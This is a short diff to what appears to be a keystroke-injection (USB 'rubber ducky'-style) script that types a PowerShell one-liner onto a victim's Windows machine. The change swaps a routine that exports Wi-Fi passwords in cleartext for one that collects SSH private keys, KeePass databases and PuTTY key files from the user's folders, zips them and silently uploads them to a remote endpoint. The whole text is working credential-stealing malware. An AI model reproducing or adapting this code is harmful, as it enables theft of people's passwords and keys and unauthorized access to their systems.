@@ -15,8 +15,13 @@ STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
-STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\w';if(Test-Path
-STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;netsh wlan export profile key=clear
-STRING  folder=$o|Out-Null;$z=$env:TEMP+'\w.zip';Compress-Archive -Path ($o+'\*') -DestinationPath $z
-STRING  -Force;UD $z 'wifi-profiles'"
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\vf';if(Test-Path
+STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;$ss=$env:USERPROFILE+'\.ssh';if(Test-Path
+STRING  $ss){Copy-Item ($ss+'\id_*') $o -Force -EA 0}foreach($d in 'Desktop','Documents'){$b=Join-Path
+STRING  $env:USERPROFILE $d;if(!(Test-Path $b)){continue};Get-ChildItem $b -File -Filter *.kdbx -EA
+STRING  0|Select-Object -First 5|Copy-Item -Destination $o -Force -EA 0;Get-ChildItem $b -File -Filter
+STRING  *.ppk -EA 0|Select-Object -First 5|Copy-Item -Destination $o -Force -EA 0}$c=@(Get-ChildItem
+STRING  $o -File -EA 0).Count;if($c -gt 0){Compress-Archive -Path ($o+'\*') -DestinationPath
+STRING  ($env:TEMP+'\vf.zip') -Force;UD ($env:TEMP+'\vf.zip') 'credential-files'}else{'Tiada fail
+STRING  kredensial'|Out-File ($o+'\_none.txt');UD ($o+'\_none.txt') 'credential-files'}"
 ENTER
